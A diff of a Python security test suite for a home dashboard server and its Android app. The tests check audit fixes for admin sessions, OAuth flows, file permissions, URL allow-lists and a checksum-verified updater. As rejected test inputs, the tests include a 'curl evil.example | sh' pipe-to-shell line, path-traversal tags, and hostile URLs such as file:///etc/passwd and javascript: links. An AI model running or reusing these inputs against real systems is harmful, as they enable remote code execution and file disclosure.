@@ -26,7 +26,7 @@ from starlette.websockets import WebSocketDisconnect
 import security
 import server
 from server import _app
-from test_integration import ADMIN_ORIGIN, BASE_URL, WS_URL, _receive_until, mock_hardware  # noqa: F401
+from test_integration import ADMIN_ORIGIN, BASE_URL, WS_URL, _receive_until, admin_headers, mock_hardware  # noqa: F401
 
 LOOPBACK = ("127.0.0.1", 50000)
 LAN_PEER = ("192.168.0.50", 50001)
@@ -49,6 +49,8 @@ def app(mock_hardware, tmp_path, monkeypatch):
     monkeypatch.setitem(server.config, "spot_id", "")
     monkeypatch.setitem(server.config, "spot_secret", "")
     server._oauth_states.clear()
+    server._oauth_flows.clear()
+    server._oauth_launch.clear()
     with patch("server.save_config"), TestClient(_app, base_url=BASE_URL, client=LOOPBACK) as client:
         yield client
     server.config.clear()
@@ -68,7 +70,7 @@ def _peer(client, address):
 
 @contextlib.contextmanager
 def _admin(client):
-    with client.websocket_connect(WS_URL, headers=ADMIN_ORIGIN) as ws:
+    with client.websocket_connect(WS_URL, headers=admin_headers()) as ws:
         ws.send_json({"type": "auth"})
         assert ws.receive_json()["data"]["role"] == "admin"
         yield ws
@@ -231,9 +233,74 @@ def test_admin_needs_loopback_and_the_dashboard_origin(app):
         with _peer(app, peer), app.websocket_connect(WS_URL, headers=headers) as ws:
             ws.send_json({"type": "auth"})
             assert _closed_with(ws) == server.WS_CLOSE_UNAUTHORIZED, (peer, headers)
-    with _peer(app, LOOPBACK), app.websocket_connect(WS_URL, headers={"origin": "http://localhost:8888"}) as ws:
+    with _peer(app, LOOPBACK), app.websocket_connect(WS_URL, headers=admin_headers("http://localhost:8888")) as ws:
         ws.send_json({"type": "auth"})
         assert ws.receive_json()["data"]["role"] == "admin"
+
+
+# ── Audit #1: loopback + Origin is not enough for admin ───────────────────────
+
+def test_loopback_with_the_admin_origin_but_no_cookie_is_not_admin(app):
+    """Any local process (another OS user, a sandboxed app) can send this Origin."""
+    for headers in (ADMIN_ORIGIN, {**ADMIN_ORIGIN, "cookie": f"{security.ADMIN_COOKIE}=1.2.3"},
+                    {**ADMIN_ORIGIN, "cookie": f"{security.ADMIN_COOKIE}=" + "0" * 40}):
+        with app.websocket_connect(WS_URL, headers=headers) as ws:
+            ws.send_json({"type": "auth"})
+            assert _closed_with(ws) == server.WS_CLOSE_UNAUTHORIZED, headers
+
+
+def test_the_admin_cookie_does_not_make_a_lan_peer_admin(app):
+    with _peer(app, LAN_PEER), app.websocket_connect(WS_URL, headers=admin_headers()) as ws:
+        ws.send_json({"type": "auth"})
+        assert _closed_with(ws) == server.WS_CLOSE_UNAUTHORIZED
+
+
+def test_a_launch_code_sets_the_admin_cookie_once(app):
+    code = server.admin_sessions.mint_launch()
+    first = app.get(f"/?admin={code}", follow_redirects=False)
+    assert first.status_code in (302, 303, 307)
+    assert first.headers["location"] == "/"
+    set_cookie = first.headers["set-cookie"]
+    assert set_cookie.startswith(security.ADMIN_COOKIE + "=")
+    assert "httponly" in set_cookie.lower() and "samesite=strict" in set_cookie.lower()
+    value = set_cookie.split(";", 1)[0].split("=", 1)[1]
+    assert server.admin_sessions.check(value)
+    again = app.get(f"/?admin={code}", follow_redirects=False)
+    assert "set-cookie" not in again.headers
+    with app.websocket_connect(WS_URL, headers={**ADMIN_ORIGIN, "cookie": f"{security.ADMIN_COOKIE}={value}"}) as ws:
+        ws.send_json({"type": "auth"})
+        assert ws.receive_json()["data"]["role"] == "admin"
+
+
+def test_a_launch_code_from_the_lan_sets_no_cookie(app):
+    code = server.admin_sessions.mint_launch()
+    server.origin_policy.set_lan_ips(["192.168.0.10"])
+    with _peer(app, LAN_PEER):
+        res = app.get(f"http://192.168.0.10:8888/?admin={code}", follow_redirects=False)
+    assert "set-cookie" not in res.headers
+    assert server.admin_sessions.redeem(code)    # not spent by the refused attempt
+
+
+def test_admin_sessions_codes_expire_and_cookies_are_signed(tmp_path):
+    now = [1000.0]
+    s = security.AdminSessions(str(tmp_path / "k"), clock=lambda: now[0], monotonic=lambda: now[0])
+    assert not s.check("x")                       # no key: nobody is admin
+    s.load()
+    assert os.stat(tmp_path / "k").st_mode & 0o777 == 0o600 or sys.platform.startswith("win")
+    code = s.mint_launch(ttl=10)
+    now[0] += 11
+    assert not s.redeem(code)
+    assert not s.redeem("")
+    cookie = s.cookie()
+    assert s.check(cookie)
+    body, _, mac = cookie.rpartition(".")
+    assert not s.check(f"{body}.{'0' * len(mac)}")
+    assert not s.check(f"{int(now[0]) + 5}.{body.split('.')[1]}.{mac}")
+    now[0] += security.ADMIN_SESSION_MAX_AGE_S + 1
+    assert not s.check(cookie)
+    again = security.AdminSessions(str(tmp_path / "k"), clock=lambda: now[0])
+    again.load()
+    assert again._key == s._key                   # survives a restart
 
 
 def test_pairing_approved_on_the_pc_issues_a_working_token(app, tmp_path):
@@ -291,15 +358,15 @@ def test_pairing_limits():
         first = requests.open("10.0.0.1", "A")
         with pytest.raises(security.PairingRefused, match="busy"):
             requests.open("10.0.0.1", "A again")          # one pending per IP
-        for i in range(2, 6):
+        for i in range(2, security.PAIR_RATE_MAX + 1):
             requests.open(f"10.0.0.{i}", "B")
         with pytest.raises(security.PairingRefused, match="rate_limited"):
-            requests.open("10.0.0.9", "C")                # five per minute, across IPs
+            requests.open("10.0.0.99", "C")               # PAIR_RATE_MAX per minute, across IPs
         now[0] = 61.0
         assert not requests.decide(first.id, True)        # expired: cannot be approved late
         for req in requests.pending():
             requests.close(req)
-        requests.open("10.0.0.9", "C")                    # a minute later there is room again
+        requests.open("10.0.0.99", "C")                   # a minute later there is room again
     asyncio.run(scenario())
 
 
@@ -539,7 +606,7 @@ def test_local_control_routes_need_loopback_json_and_the_token(app):
 
 def test_oauth_routes_are_loopback_only(app):
     with _peer(app, LAN_PEER):
-        for path in ("/callback?code=x", "/disc_callback?code=x", "/spotify_login"):
+        for path in ("/callback?code=x", "/disc_callback?code=x", "/spotify_login", "/bnet_login", "/bnet_callback"):
             assert app.get(path, follow_redirects=False).status_code == 403, path
     assert app.get("/callback", follow_redirects=False).status_code == 307
 
@@ -550,9 +617,7 @@ def test_update_routes_are_gone_from_http(app):
 
 
 def test_local_art_needs_a_url_signed_for_the_current_cover(app, tmp_path):
-    cover = tmp_path / "cover.png"
-    cover.write_bytes(b"\x89PNG")
-    with patch("server.media_module.get_last_mpris_art_path", return_value=str(cover)):
+    with patch("server.media_module.get_cover", return_value=(b"\x89PNG\r\n\x1a\n", "image/png")):
         signed = server._signed_media({"art_url": "/api/local_art?h=abc"})["art_url"]
         assert app.get("/api/local_art?h=abc").status_code == 404
         assert app.get("/api/local_art?h=abc&k=" + "0" * 32).status_code == 404
@@ -625,10 +690,22 @@ def _query(url):
     return {k: v[0] for k, v in parse_qs(urlparse(url).query).items()}
 
 
+def _login(app, provider="spotify", path="/spotify_login"):
+    """Start a sign-in as the PC's page does: a one-time link from the admin socket,
+    opened in a browser (the TestClient keeps the flow cookie, like the browser)."""
+    with _admin(app) as ws:
+        ws.send_json({"type": "oauth_link", "data": {"provider": provider}})
+        link = _receive_until(ws, "oauth_link")["data"]
+    assert link["provider"] == provider and link["path"].startswith(path + "?l=")
+    res = app.get(link["path"], follow_redirects=False)
+    assert res.status_code == 307, res.text
+    return _query(res.headers["location"])["state"]
+
+
 def test_spotify_sign_in_needs_the_state_it_was_started_with(app):
     server.config.update(spot_id="client-id", spot_secret="client-secret")
     with patch.object(server.SpotifyOAuth, "get_access_token") as exchange:
-        state = _query(app.get("/spotify_login", follow_redirects=False).headers["location"])["state"]
+        state = _login(app)
         assert len(state) >= 32
         for bad in ("", "wrong", state + "x"):
             assert app.get(f"/callback?code=c&state={bad}", follow_redirects=False).status_code == 400
@@ -640,10 +717,63 @@ def test_spotify_sign_in_needs_the_state_it_was_started_with(app):
         assert app.get(f"/callback?code=c&state={state}", follow_redirects=False).status_code == 400
 
 
+# ── Audit #2: a sign-in belongs to the browser that started it ────────────────
+
+def test_sign_in_cannot_be_started_without_a_link_from_the_pc(app):
+    """Another local process could read the state from the redirect and finish it."""
+    server.config.update(spot_id="client-id", spot_secret="client-secret")
+    for path in ("/spotify_login", "/spotify_login?l=forged", "/bnet_login", "/bnet_login?l=x"):
+        res = app.get(path, follow_redirects=False)
+        assert res.status_code == 403 and "location" not in res.headers, path
+
+
+def test_a_sign_in_link_works_once_and_for_its_provider(app):
+    server.config.update(spot_id="client-id", spot_secret="client-secret")
+    with _admin(app) as ws:
+        ws.send_json({"type": "oauth_link", "data": {"provider": "spotify"}})
+        path = _receive_until(ws, "oauth_link")["data"]["path"]
+        ws.send_json({"type": "oauth_link", "data": {"provider": "evil"}})
+        assert _receive_until(ws, "refused")["data"]["reason"] == "invalid"
+    code = path.split("?l=", 1)[1]
+    assert app.get(f"/bnet_login?l={code}", follow_redirects=False).status_code == 403
+    assert app.get(path, follow_redirects=False).status_code == 307
+    assert app.get(path, follow_redirects=False).status_code == 403
+
+
+def test_devices_cannot_ask_for_a_sign_in_link(app):
+    with _device(app, _paired_token()) as dev:
+        dev.send_json({"type": "oauth_link", "data": {"provider": "spotify"}})
+        assert _receive_until(dev, "refused")["data"]["reason"] == "admin_only"
+
+
+def test_the_callback_needs_the_cookie_of_the_browser_that_started_it(app):
+    server.config.update(spot_id="client-id", spot_secret="client-secret")
+    with patch.object(server.SpotifyOAuth, "get_access_token") as exchange:
+        state = _login(app)
+        first, second = _login(app), state
+        assert first != second                                     # each sign-in its own state
+        cookie = app.cookies.get("td_oauth_spotify")
+        assert cookie
+        app.cookies.clear()
+        assert app.get(f"/callback?code=c&state={state}", follow_redirects=False).status_code == 400
+        app.cookies.set("td_oauth_spotify", "wrong", domain="127.0.0.1")
+        assert app.get(f"/callback?code=c&state={state}", follow_redirects=False).status_code == 400
+        exchange.assert_not_called()
+
+
+def test_the_flow_cookie_is_http_only_and_lax(app):
+    server.config.update(spot_id="client-id", spot_secret="client-secret")
+    with _admin(app) as ws:
+        ws.send_json({"type": "oauth_link", "data": {"provider": "spotify"}})
+        path = _receive_until(ws, "oauth_link")["data"]["path"]
+    set_cookie = app.get(path, follow_redirects=False).headers["set-cookie"].lower()
+    assert set_cookie.startswith("td_oauth_spotify=") and "httponly" in set_cookie and "samesite=lax" in set_cookie
+
+
 def test_spotify_sign_in_says_why_it_failed(app):
     # It used to fail silently: a refused consent or a bad secret looked like nothing happened.
     server.config.update(spot_id="client-id", spot_secret="client-secret")
-    login = lambda: _query(app.get("/spotify_login", follow_redirects=False).headers["location"])["state"]
+    login = lambda: _login(app)
     denied = app.get(f"/callback?error=access_denied&state={login()}", follow_redirects=False)
     assert denied.status_code == 400 and "access_denied" in denied.text and "cancelled" in denied.text
     # Refused on Spotify's side: the Client ID and Redirect URI were fine, so say what else it is.
@@ -889,21 +1019,21 @@ def test_update_installer_must_match_the_release_checksum(monkeypatch):
 
     monkeypatch.setattr(server, "_download", fake_download)
     monkeypatch.setattr(server, "get_os_target", lambda: "linux")
-    path = server._fetch_verified_installer("v0.11.0")
+    path = server._fetch_verified_installer("v99.0.0")
     try:
         assert Path(path).read_bytes() == body
     finally:
         os.unlink(path)
-    assert all(u.startswith(f"{server.RELEASE_DOWNLOAD_URL}/v0.11.0/") for u in urls)
+    assert all(u.startswith(f"{server.RELEASE_DOWNLOAD_URL}/v99.0.0/") for u in urls)
 
     files["setup.sh"] = body + b"curl evil.example | sh\n"
     with pytest.raises(ValueError, match="SHA256SUMS"):
-        server._fetch_verified_installer("v0.11.0")
+        server._fetch_verified_installer("v99.0.0")
     files["SHA256SUMS"] = b""
     with pytest.raises(ValueError):
-        server._fetch_verified_installer("v0.11.0")
+        server._fetch_verified_installer("v99.0.0")
     urls.clear()
-    for tag in ("main", "v0.11.0/../../evil", "v1"):
+    for tag in ("main", "v99.0.0/../../evil", "v1"):
         with pytest.raises(ValueError, match="not a release tag"):
             server._fetch_verified_installer(tag)
     assert urls == []
@@ -924,15 +1054,15 @@ def test_update_runs_the_installer_without_a_shell(monkeypatch, tmp_path):
     monkeypatch.setattr(server, "_update_running", False)
 
     async def scenario():
-        assert server._start_update("v0.11.0")
-        assert not server._start_update("v0.11.0")     # one at a time
+        assert server._start_update("v99.0.0")
+        assert not server._start_update("v99.0.0")     # one at a time
         for _ in range(50):
             await asyncio.sleep(0.01)
             if calls and not server._update_running:
                 break
     asyncio.run(scenario())
     assert calls["argv"] == ("bash", str(installer))
-    assert calls["env"]["TD_RELEASE_TAG"] == "v0.11.0" and calls["env"]["AUTO_UPDATE"] == "1"
+    assert calls["env"]["TD_RELEASE_TAG"] == "v99.0.0" and calls["env"]["AUTO_UPDATE"] == "1"
     assert not installer.exists()                     # removed after the failed run
     assert server._update_running is False
 
@@ -988,7 +1118,7 @@ def test_on_windows_the_app_exits_for_the_installer_to_finish(monkeypatch, tmp_p
             if "exit" in seen:
                 break
     asyncio.run(scenario())
-    assert seen["argv"][0] == "powershell" and seen["argv"][-1] == str(installer)
+    assert seen["argv"][0].lower().endswith("\\powershell.exe") and seen["argv"][-1] == str(installer)
     assert seen["env"]["TD_WAIT_PID"] == str(os.getpid()) and seen["flags"] == 0x08000000   # no console window
     assert seen["exit"] == 0
     assert installer.exists()                         # the hidden copy runs from it, and removes it
@@ -1012,3 +1142,489 @@ def test_run_update_needs_a_published_update(app, monkeypatch):
         admin.send_json({"type": "run_update"})
         assert _receive_until(admin, "refused")["data"] == {"action": "run_update", "reason": "no_update"}
     start.assert_not_called()
+
+
+# ── Audit #3: secrets on disk are this user's only ────────────────────────────
+
+posix_only = pytest.mark.skipif(os.name != "posix", reason="file modes are POSIX")
+
+
+@posix_only
+def test_save_config_writes_a_private_file(tmp_path, monkeypatch):
+    path = tmp_path / "config.json"
+    path.write_text("{}")
+    os.chmod(path, 0o644)
+    monkeypatch.setattr(server, "CONFIG_FILE", str(path))
+    old = os.umask(0o022)
+    try:
+        server.save_config()
+    finally:
+        os.umask(old)
+    assert os.stat(path).st_mode & 0o777 == 0o600
+    assert json.loads(path.read_text()) == server.config
+
+
+@posix_only
+def test_migrated_config_and_spotify_token_are_private(tmp_path, monkeypatch):
+    base, data = tmp_path / "base", tmp_path / "data"
+    base.mkdir()
+    data.mkdir()
+    (base / "config.json").write_text(json.dumps({"spot_secret": "s"}))
+    (base / ".cache").write_text('{"access_token": "t"}')
+    for f in base.iterdir():
+        os.chmod(f, 0o644)
+    monkeypatch.setattr(server, "BASE_DIR", str(base))
+    monkeypatch.setattr(server, "CONFIG_FILE", str(data / "config.json"))
+    monkeypatch.setattr(server, "SPOTIFY_CACHE_FILE", str(data / "spotify_token.json"))
+    monkeypatch.setattr(server, "WEATHER_CACHE_FILE", str(data / "weather_cache.json"))
+    old = os.umask(0o022)
+    try:
+        server._migrate_config()
+        assert os.stat(data / "config.json").st_mode & 0o777 == 0o600
+        assert os.stat(data / "spotify_token.json").st_mode & 0o777 == 0o600
+        # A merge into an existing config keeps it private too.
+        os.chmod(data / "config.json", 0o644)
+        server._migrate_config()
+        assert os.stat(data / "config.json").st_mode & 0o777 == 0o600
+    finally:
+        os.umask(old)
+
+
+@posix_only
+def test_the_data_folder_is_private(tmp_path):
+    folder = tmp_path / "touch-dashboard"
+    folder.mkdir(mode=0o755)
+    (folder / "spotify_token.json").write_text("{}")
+    os.chmod(folder / "spotify_token.json", 0o644)
+    server._private_data_dir(str(folder), ["spotify_token.json", "config.json"])
+    assert os.stat(folder).st_mode & 0o777 == 0o700
+    assert os.stat(folder / "spotify_token.json").st_mode & 0o777 == 0o600
+    server._private_data_dir(str(tmp_path / "new"), [])
+    assert os.stat(tmp_path / "new").st_mode & 0o777 == 0o700
+
+
+def test_the_local_control_token_is_removed_at_a_clean_exit(tmp_path):
+    t = security.LocalControlToken(str(tmp_path / security.LOCAL_TOKEN_FILE))
+    t.rotate()
+    token = security.read_local_token(str(tmp_path))
+    assert t.check(token)
+    t.clear()
+    assert not t.check(token) and not (tmp_path / security.LOCAL_TOKEN_FILE).exists()
+    # A newer instance's token is left alone.
+    t.rotate()
+    security.write_private(str(tmp_path / security.LOCAL_TOKEN_FILE), "newer")
+    t.clear()
+    assert security.read_local_token(str(tmp_path)) == "newer"
+
+
+# ── Audit #13 / #14: links from messages ──────────────────────────────────────
+
+def test_only_this_repositorys_apk_downloads_are_offered():
+    ok = "https://github.com/Liburn-Bajraktari/Detent/releases/download/v1.2.0/Detent-v1.2.0.apk"
+    assert server._apk_url_ok(ok)
+    for bad in ("javascript:alert(1)", "http://github.com/Liburn-Bajraktari/Detent/releases/download/v1.2.0/Detent-v1.2.0.apk",
+                "https://evil.example/Detent-v1.2.0.apk",
+                "https://github.com/someone/Detent/releases/download/v1.2.0/Detent-v1.2.0.apk",
+                "https://github.com/Liburn-Bajraktari/Detent/releases/download/v1.2.0/../x.apk",
+                ok + "?x", None, 5):
+        assert not server._apk_url_ok(bad), bad
+
+
+class _Window:
+    def __init__(self, url):
+        self.url = url
+
+    def get_current_url(self):
+        return self.url
+
+
+def test_the_desktop_window_opens_only_web_links_and_only_for_its_own_page(monkeypatch):
+    import desktop
+    opened = []
+    monkeypatch.setattr(desktop.webbrowser, "open", lambda url: opened.append(url))
+    api = desktop.DesktopApi(local_ip="192.168.0.10", quit_fn=lambda: None, port=8888)
+    api._window = _Window("http://127.0.0.1:8888/")
+    for bad in ("file:///etc/passwd", "javascript:alert(1)", "\\\\evil\\share\\x.exe", "cmd.exe", "-flag",
+                "https://", "https://x.example/\nfoo", "ms-settings:", "smb://evil/x", 42, None):
+        api.open_url(bad)
+    assert opened == []
+    api.open_url("https://discord.com/oauth2/authorize?client_id=1")
+    api.open_url("http://127.0.0.1:8888/spotify_login?l=abc")
+    assert opened == ["https://discord.com/oauth2/authorize?client_id=1", "http://127.0.0.1:8888/spotify_login?l=abc"]
+    # A page that is not the dashboard (the window was navigated away) opens nothing.
+    for elsewhere in ("https://evil.example/", "http://127.0.0.1:9999/", "file:///tmp/x.html", None):
+        opened.clear()
+        api._window = _Window(elsewhere)
+        api.open_url("https://example.com/")
+        assert opened == [], elsewhere
+
+
+# ── Audit #15: the Android app's page is not a file:// page ───────────────────
+
+ANDROID = Path(__file__).resolve().parent.parent / "android"
+
+
+def test_the_app_page_origin_is_accepted_and_others_are_not():
+    policy = security.OriginPolicy(8888, lambda: ["192.168.0.10"])
+    assert policy.origin_allowed("http://appassets.androidplatform.net", "192.168.0.50", "")
+    for bad in ("http://appassets.androidplatform.net.evil.example", "https://evil.example",
+                "http://appassets.androidplatform.net:8080"):
+        assert not policy.origin_allowed(bad, "192.168.0.50", ""), bad
+
+
+def test_the_app_webview_has_no_file_access_and_a_csp():
+    java = (ANDROID / "src/dev/touchdashboard/app/MainActivity.java").read_text(encoding="utf-8")
+    for setting in ("setAllowFileAccess", "setAllowFileAccessFromFileURLs", "setAllowUniversalAccessFromFileURLs"):
+        assert f"s.{setting}(false);" in java and f"s.{setting}(true);" not in java, setting
+    assert 'static final String PAGE = ORIGIN + "/index.html";' in java
+    assert "shouldInterceptRequest" in java and '"Content-Security-Policy", CSP' in java
+    assert "object-src 'none'" in java
+    # The bridge answers only the app's own page, info() included.
+    assert "return isOwnPage(currentUrl);" in java and 'if (!trusted()) return "{}";' in java
+    assert "startsWith(ASSET_PREFIX)" not in java
+    assert ".addCategory(Intent.CATEGORY_BROWSABLE));" in java.split("public void openUrl", 1)[1]
+
+
+def test_the_app_carries_its_pairing_over_from_file_storage():
+    java = (ANDROID / "src/dev/touchdashboard/app/MainActivity.java").read_text(encoding="utf-8")
+    migrate = (ANDROID / "assets/migrate.html").read_text(encoding="utf-8")
+    build = (Path(__file__).resolve().parent.parent / "scripts/build-android.sh").read_text(encoding="utf-8")
+    assert "TDAndroid.migrate(JSON.stringify(o))" in migrate
+    assert 'MIGRATE_PAGE = "file:///android_asset/migrate.html"' in java and "public String takeStorage()" in java
+    assert 'static final String ORIGIN = "http://" + ORIGIN_HOST;' in java       # no mixed content: covers load
+    assert "MIXED_CONTENT_ALWAYS_ALLOW" not in java
+    assert 'cp android/assets/migrate.html "$BUILD/assets/migrate.html"' in build
+    html = (Path(__file__).resolve().parent.parent / "templates/index.html").read_text(encoding="utf-8")
+    assert html.index("TDAndroid.takeStorage()") < html.index('<script src="static/themes.js">')
+
+
+def test_updates_are_https_only_in_the_app():
+    xml = (ANDROID / "res/xml/network_security_config.xml").read_text(encoding="utf-8")
+    assert '<domain-config cleartextTrafficPermitted="false">' in xml and "github.com" in xml
+    assert "<domain includeSubdomains=\"false\">appassets" not in xml    # the app's own http page
+
+
+
+def test_local_art_is_served_from_memory_with_its_own_type(app):
+    """Audit #16: never a file from disk, never sniffed as something else."""
+    with patch("server.media_module.get_cover", return_value=(b"\x89PNG\r\n\x1a\n", "image/png")):
+        signed = server._signed_media({"art_url": "/api/local_art?h=abc"})["art_url"]
+        res = app.get(signed)
+    assert res.status_code == 200 and res.headers["content-type"] == "image/png"
+    assert res.headers["x-content-type-options"] == "nosniff"
+    assert res.headers.get("content-disposition", "").startswith("inline")
+    with patch("server.media_module.get_cover", return_value=None):
+        assert app.get(signed).status_code == 404
+
+
+# ── Audit #18 / #19: the release workflow ─────────────────────────────────────
+
+WORKFLOW = Path(__file__).resolve().parent.parent / ".github" / "workflows" / "release.yml"
+
+
+def _steps():
+    yaml = pytest.importorskip("yaml")      # not a project dependency: these run where PyYAML is installed
+    jobs = yaml.safe_load(WORKFLOW.read_text(encoding="utf-8"))["jobs"]
+    return {name: job.get("steps", []) for name, job in jobs.items()}
+
+
+def test_no_expression_is_pasted_into_a_script():
+    for job, steps in _steps().items():
+        for step in steps:
+            code = (step.get("run") or "") + ((step.get("with") or {}).get("script") or "")
+            assert not re.search(r"\$\{\{\s*(github\.event|steps\.|github\.head_ref|inputs\.)", code), (job, step.get("name"))
+
+
+def test_versions_and_tags_are_checked_before_use():
+    rule = r"^v[0-9]+\.[0-9]+\.[0-9]+$"
+    steps = _steps()
+    version = next(s for s in steps["auto-release"] if s.get("id") == "version")
+    assert "COMMIT_MSG" in version["env"] and rule.replace("\\", "\\\\") in version["run"].replace("\\", "\\\\")
+    for job in ("publish-aur", "windows-app"):
+        first = steps[job][0]
+        assert first["name"] == "Check the tag" and rule in first["run"], job
+    names = [s.get("name") or s.get("uses") for s in steps["publish-aur"]]
+    assert names.index("Check the tag") < names.index("Update PKGBUILD version")
+
+
+def test_the_aur_job_keeps_its_key_late_and_its_host_pinned():
+    text = WORKFLOW.read_text(encoding="utf-8")
+    assert "NOPASSWD" not in text and "ssh-keyscan" not in text
+    steps = _steps()["publish-aur"]
+    names = [s.get("name") or s.get("uses") for s in steps]
+    with_key = [n for s, n in zip(steps, names) if "AUR_SSH_PRIVATE_KEY" in str(s)]
+    assert with_key == ["Push to AUR"] and names.index("Push to AUR") > names.index("Generate checksums and .SRCINFO")
+    push = steps[names.index("Push to AUR")]["run"]
+    assert "aur.archlinux.org ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIEuBKrPzbawxA/k2g6NcyV5jmqwJ2s+zpgZGZ7tpLIcN" in push
+    assert "StrictHostKeyChecking=yes" in push
+    yaml = pytest.importorskip("yaml")
+    assert yaml.safe_load(text)["jobs"]["publish-aur"]["permissions"] == {"contents": "read"}
+
+
+# ── Audit #20 / H15: the updater never goes back, never leaves https ──────────
+
+def _run_check(listing_bytes):
+    import io
+    saved = (server.update_available, server.latest_version, server.update_apk_url, server.update_notes)
+    server.update_available, server.latest_version = False, ""
+    try:
+        with patch("server.urllib.request.urlopen", return_value=io.BytesIO(listing_bytes)):
+            asyncio.run(server.check_for_updates())
+        return server.update_available, server.latest_version
+    finally:
+        server.update_available, server.latest_version, server.update_apk_url, server.update_notes = saved
+
+
+def test_an_older_release_is_never_offered():
+    older = [{"tag_name": "v0.11.0", "prerelease": False, "draft": False, "body": "", "assets": []}]
+    assert _run_check(json.dumps(older).encode()) == (False, "")
+    newer = [{"tag_name": "v99.0.0", "prerelease": False, "draft": False, "body": "", "assets": []}]
+    assert _run_check(json.dumps(newer).encode()) == (True, "v99.0.0")
+
+
+def test_a_downgrade_is_refused_before_anything_is_downloaded():
+    with patch("server._download", side_effect=AssertionError("downloaded")):
+        with pytest.raises(ValueError):
+            server._fetch_verified_installer("v0.11.0")
+        with pytest.raises(ValueError):
+            server._fetch_verified_installer(f"v{server.VERSION}")
+
+
+def test_a_huge_release_list_is_not_read_whole():
+    import io
+    reads = []
+
+    class Body(io.BytesIO):
+        def read(self, n=-1):
+            reads.append(n)
+            return super().read(n)
+
+    with patch("server.urllib.request.urlopen", return_value=Body(b"[" + b" " * (3 << 20) + b"]")):
+        asyncio.run(server.check_for_updates())
+    assert reads and all(0 < n <= server.RELEASES_MAX_BYTES + 1 for n in reads)
+
+
+def test_a_redirect_to_plain_http_is_refused():
+    import urllib.error
+    import urllib.request
+    handler = server._HttpsOnlyRedirects()
+    req = urllib.request.Request("https://github.com/x")
+    with pytest.raises(urllib.error.HTTPError):
+        handler.redirect_request(req, None, 302, "Found", {}, "http://evil.example/setup.sh")
+    ok = handler.redirect_request(req, None, 302, "Found", {}, "https://objects.githubusercontent.com/x")
+    assert ok.full_url == "https://objects.githubusercontent.com/x"
+    with pytest.raises(ValueError):
+        server._download("http://github.com/x", 10)
+
+
+def test_the_weather_is_asked_for_over_https(monkeypatch):
+    """Audit #21: the OpenWeatherMap key is in the query string."""
+    asked = []
+
+    class Res:
+        def json(self):
+            return {}
+
+    monkeypatch.setitem(server.config, "weather_api", "key")
+    monkeypatch.setitem(server.config, "weather_city", "Pristina")
+    monkeypatch.setattr(server.REQ_SESSION, "get", lambda url, **kw: asked.append(url) or Res())
+    monkeypatch.setattr(server, "weather_update_event", None, raising=False)
+    monkeypatch.setattr(server, "WEATHER_CACHE_FILE", "/nonexistent/weather_cache.json")
+    monkeypatch.setattr(server, "last_weather_data", {"timestamp": 0})
+    task = None
+
+    async def once():
+        nonlocal task
+        task = asyncio.ensure_future(server.fetch_weather())
+        for _ in range(50):
+            await asyncio.sleep(0.01)
+            if asked:
+                break
+        task.cancel()
+
+    asyncio.run(once())
+    assert asked and asked[0].startswith("https://api.openweathermap.org/")
+
+
+# ── Audit #22: one LAN address cannot use up pairing for everyone ─────────────
+
+def test_one_address_opening_and_cancelling_is_limited_alone():
+    now = [0.0]
+
+    async def run():
+        p = security.PairingRequests(clock=lambda: now[0])
+        for i in range(security.PAIR_PER_IP_MAX):
+            p.close(p.open("192.168.0.66", "x"))          # open, then cancel at once
+            now[0] += 1
+        with pytest.raises(security.PairingRefused) as e:
+            p.open("192.168.0.66", "x")
+        assert e.value.reason == "rate_limited"
+        assert p.open("192.168.0.70", "Tablet")            # someone else can still pair
+        now[0] += security.PAIR_RATE_WINDOW_S
+        assert p.open("192.168.0.66", "x")                 # after the window, again
+
+    asyncio.run(run())
+
+
+def test_pairing_requests_wake_the_window_at_most_every_so_often(monkeypatch):
+    woken = []
+    monkeypatch.setattr(server._desktop_module, "wakeup", lambda: woken.append(1))
+    clock = [1000.0]
+    monkeypatch.setattr(server.time, "monotonic", lambda: clock[0])
+    monkeypatch.setattr(server, "_last_pair_wakeup", float("-inf"), raising=False)
+    server._wake_for_pairing()
+    server._wake_for_pairing()
+    clock[0] += server.PAIR_WAKEUP_EVERY_S + 1
+    server._wake_for_pairing()
+    assert len(woken) == 2
+
+
+def test_tablets_power_off_only_while_the_pc_allows_it(app, monkeypatch):
+    calls = []
+
+    async def fake(ws, action):
+        calls.append(action)
+    monkeypatch.setattr(server, "_handle_action", fake)
+    token = _paired_token()
+    monkeypatch.setitem(server.config, "device_power_off", False)
+    with _device(app, token) as dev:
+        dev.send_json({"type": "action", "data": "sys_power_off"})
+        assert _receive_until(dev, "refused")["data"] == {"action": "action:sys_power_off", "reason": "disabled"}
+    monkeypatch.setitem(server.config, "device_power_off", True)
+    assert server.DEFAULT_CONFIG["device_power_off"] is True
+    assert "device_power_off" in server.DEVICE_CFG_KEYS
+
+
+# ── Audit #24 / H2: how many sockets a device keeps; revocation is not held up ─
+
+def test_one_device_cannot_hold_more_than_a_few_sockets(app):
+    token = _paired_token()
+    with contextlib.ExitStack() as stack:
+        for _ in range(server.MAX_SOCKETS_PER_DEVICE):
+            stack.enter_context(_device(app, token))
+        with _peer(app, LAN_PEER), app.websocket_connect(WS_URL, headers=APK_ORIGIN) as extra:
+            extra.send_json({"type": "auth", "token": token})
+            assert extra.receive_json()["type"] == "auth_ok"
+            assert _closed_with(extra) == server.WS_CLOSE_TRY_LATER
+        # Another device, and the PC, still get in.
+        stack.enter_context(_device(app, _paired_token("Other")))
+        stack.enter_context(_peer(app, LOOPBACK))       # the device contexts left the LAN address set
+        stack.enter_context(_admin(app))
+
+
+def test_revoking_does_not_wait_behind_device_work(app, monkeypatch):
+    """The shared thread pool busy with device handlers must not hold up a revoke."""
+    import concurrent.futures
+    import time as _time
+    token = _paired_token()
+    device_id = server.paired_devices.verify(token)["id"]
+    busy = concurrent.futures.ThreadPoolExecutor(max_workers=1)
+    blocker = threading.Event()
+
+    async def scenario():
+        loop = asyncio.get_running_loop()
+        loop.set_default_executor(busy)
+        loop.run_in_executor(None, blocker.wait)               # every default worker taken
+        start = _time.monotonic()
+        try:
+            await asyncio.wait_for(server._revoke_device(device_id, server.WS_CLOSE_UNAUTHORIZED, "revoked"), 2)
+        finally:
+            blocker.set()                                     # asyncio.run waits for the pool at its end
+        return _time.monotonic() - start
+
+    try:
+        assert asyncio.run(scenario()) < 1.0
+    finally:
+        blocker.set()
+        busy.shutdown(wait=False)
+    assert server.paired_devices.get(device_id) is None
+
+
+def test_a_device_revoked_while_its_socket_was_joining_is_closed(app, monkeypatch):
+    token = _paired_token()
+    real_add = server.ws_manager.add
+
+    def add_then_revoke(client):
+        real_add(client)
